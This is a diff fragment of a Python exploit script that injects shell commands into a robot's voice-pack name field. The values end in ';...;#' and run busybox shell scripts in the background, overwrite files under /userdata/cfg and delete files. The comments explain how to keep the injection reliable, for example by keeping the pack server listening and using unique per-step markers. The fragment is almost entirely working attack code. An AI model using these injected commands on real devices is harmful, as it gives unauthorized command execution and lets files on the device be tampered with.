@@ -288,17 +288,21 @@ def main():
                 "(/bin/busybox setsid /bin/busybox sh $W"
                 " >/dev/null 2>&1 &);#",
          "==K5B=="),
+        # NOTE: the handler rewrites music_cfg with voip_cur=<the whole Name>
+        # after every apply, so writing it here is pointless (and the resulting
+        # garbage is harmless — the queue keeps working). What matters: the
+        # robot's download must succeed, i.e. the pack server must be LISTENING
+        # (connection-refused makes the handler abort the whole apply silently).
         ("k6", f"k6;echo ==K6==>{VOICE_CONF};"
                "cp /userdata/cfg/music/default/girl_en /userdata/cfg/music/girl_en;"
-               f"echo {b64(chr(123) + chr(34) + 'voip_cur' + chr(34) + ' : ' + chr(34) + 'girl_en' + chr(34) + chr(125))}"
-               "|base64 -d>/userdata/cfg/music_cfg;"
                "rm -f /userdata/cfg/music/k*;#", "==K6=="),
     ]
-    # unique per-run markers: voice.conf persists across runs, so a stale
-    # marker from a previous fire would satisfy the check and mask failures
+    # unique per-run AND per-step markers: voice.conf persists across runs and
+    # steps, so a stale or cross-step marker would satisfy the check and mask
+    # failures (all steps once collapsed to the same ==K<rid>== string)
     rid = format(random.getrandbits(16), "04x")
-    steps = [(tag, name.replace("==K", f"==K{rid}"),
-              marker.replace("==K", f"==K{rid}"))
+    steps = [(tag, name.replace("==K", f"==K{rid}{tag}"),
+              marker.replace("==K", f"==K{rid}{tag}"))
              for tag, name, marker in steps]
 
     for tag, name, marker in steps:
